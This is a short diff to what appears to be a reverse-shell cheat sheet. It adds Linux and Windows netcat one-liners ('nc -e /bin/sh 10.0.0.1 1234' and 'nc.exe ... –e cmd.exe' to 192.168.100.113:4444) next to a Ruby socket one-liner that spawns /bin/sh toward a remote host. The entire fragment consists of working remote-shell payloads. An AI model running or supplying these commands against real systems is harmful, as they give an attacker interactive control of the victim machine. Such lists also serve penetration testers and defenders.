@@ -225,7 +225,10 @@ ruby -rsocket -e'f=TCPSocket.open("10.0.0.1",1234).to_i;exec sprintf("/bin/sh -i
 ```
 * Netcat
 ```sh
+Linux
 nc -e /bin/sh 10.0.0.1 1234
+Windows
+nc.exe 192.168.100.113 4444 –e cmd.exe
 ```
 or
 ```sh
